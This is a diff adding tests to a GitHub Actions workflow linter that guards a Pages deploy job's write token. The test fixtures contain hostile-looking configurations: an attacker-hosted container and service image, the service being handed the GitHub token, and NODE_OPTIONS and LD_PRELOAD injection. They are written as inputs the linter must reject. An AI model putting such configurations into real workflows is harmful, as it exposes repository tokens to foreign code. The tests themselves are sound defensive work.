@@ -312,7 +312,64 @@ describe("S-274 D-A: the Pages deploy job is the only write permission allowed, 
     }
     // a reusable workflow as the whole job, and no steps at all
     expect(joined(PAGES_PATH, swap(pages, step, ""))).toMatch(/job "deploy" may only run/);
-    expect(joined(PAGES_PATH, swap(pages, "    needs: build\n    runs-on: ubuntu-latest\n    permissions:\n      pages", "    needs: build\n    uses: ./.github/workflows/other.yml\n    permissions:\n      pages"))).toMatch(/job "deploy" may only run/);
+    expect(joined(PAGES_PATH, swap(pages, "    needs: build\n    runs-on: ubuntu-latest\n    permissions:\n      pages", "    needs: build\n    uses: ./.github/workflows/other.yml\n    permissions:\n      pages"))).toMatch(/job "deploy" may only have the keys/);
+  });
+
+  // S-275 F1: the write job must not be able to run code in ANY other way than its one step. These shapes carry no `run:` and no checkout,
+  // yet each one runs foreign code beside the write token (a node option, a container image, a service image, a self-hosted machine).
+  const IMAGE = "ghcr.io/attacker/x@sha256:" + "a".repeat(64);
+  const AFTER_NEEDS = "    needs: build\n";
+  const KEYS_PROBLEM = /job "deploy" may only have the keys/;
+
+  it("wall 9, job keys (S-275 F1): `container`, `services`, a job `env` (NODE_OPTIONS), `defaults`, `outputs`, `continue-on-error`, `if` and any other key on the deploy job are rejected", () => {
+    const extras: Record<string, string> = {
+      "container (the action runs inside an image someone else chose)": `    container:\n      image: ${IMAGE}\n`,
+      "services (an image runs beside the job and can be handed the token)": `    services:\n      side:\n        image: ${IMAGE}\n        env:\n          T: \${{ github.token }}\n`,
+      "env NODE_OPTIONS (runs a module inside the node action, before it, with the OIDC variables in view)": "    env:\n      NODE_OPTIONS: --import=data:text/javascript,console.log(1)\n",
+      "env LD_PRELOAD": "    env:\n      LD_PRELOAD: /tmp/x.so\n",
+      "defaults": "    defaults:\n      run:\n        shell: bash\n",
+      "outputs": "    outputs:\n      x: y\n",
+      "continue-on-error": "    continue-on-error: true\n",
+      "if: false": "    if: false\n",
+      "timeout-minutes": "    timeout-minutes: 5\n",
+      "strategy": "    strategy:\n      matrix:\n        n: [1]\n",
+      "a name": "    name: Deploy\n",
+      "uses (a reusable workflow next to runs-on)": "    uses: ./.github/workflows/other.yml\n",
+    };
+    for (const [what, block] of Object.entries(extras)) {
+      expect(joined(PAGES_PATH, swap(pages, AFTER_NEEDS, AFTER_NEEDS + block)), what).toMatch(KEYS_PROBLEM);
+    }
+  });
+
+  it("wall 9, runs-on (S-275 F1/L3): the deploy job runs on `ubuntu-latest` only (not self-hosted, not another image, not a list, not missing)", () => {
+    const from = "    runs-on: ubuntu-latest\n    permissions:\n      pages";
+    for (const runsOn of ["self-hosted", "ubuntu-22.04", "[ubuntu-latest, self-hosted]", "windows-latest", "${{ vars.RUNNER }}"]) {
+      const bad = swap(pages, from, `    runs-on: ${runsOn}\n    permissions:\n      pages`);
+      expect(joined(PAGES_PATH, bad), runsOn).toMatch(KEYS_PROBLEM);
+    }
+    expect(joined(PAGES_PATH, swap(pages, from, "    permissions:\n      pages"))).toMatch(KEYS_PROBLEM);
+  });
+
+  it("wall 9, the allowed keys stay allowed: needs, runs-on, permissions, environment, steps (the real file has exactly those)", () => {
+    const job = (yaml.load(pages) as { jobs: { deploy: Record<string, unknown> } }).jobs.deploy;
+    expect(Object.keys(job).sort()).toEqual(["environment", "needs", "permissions", "runs-on", "steps"]);
+    expect(job["runs-on"]).toBe("ubuntu-latest");
+    expect(lintWorkflow(PAGES_PATH, pages)).toEqual([]);
+  });
+
+  it("wall 10, workflow level (S-275 F1): `env` (NODE_OPTIONS, LD_PRELOAD) and `defaults` at the top of pages.yml are rejected; the build job's own `env` stays allowed", () => {
+    for (const block of ["env:\n  NODE_OPTIONS: --import=data:text/javascript,console.log(1)\n", "env:\n  LD_PRELOAD: /tmp/x.so\n", "env:\n", "env: {}\n", "defaults:\n  run:\n    shell: bash\n", "defaults:\n"]) {
+      expect(joined(PAGES_PATH, swap(pages, "permissions: {}\n", "permissions: {}\n" + block)), block).toMatch(/workflow-level "(env|defaults)"/);
+    }
+    expect(pages).toContain("    env:\n      SITE_BASE_PATH: /spectravo");
+    expect(lintWorkflow(PAGES_PATH, pages)).toEqual([]);
+  });
+
+  it("wall 10 is for pages.yml only: another workflow may have a top-level `env`", () => {
+    const withEnv = goodWorkflow.replace("permissions:\n  contents: read\n", "permissions:\n  contents: read\nenv:\n  A: b\n");
+    expect(withEnv).not.toBe(goodWorkflow);
+    expect(lintWorkflow("good.yml", withEnv)).toEqual([]);
+    expect(lintWorkflow(".github/workflows/ci.yml", withEnv)).toEqual([]);
   });
 
   it("the deploy action stays pinned: a movable tag on it is rejected by the pin rule even inside the exception", () => {
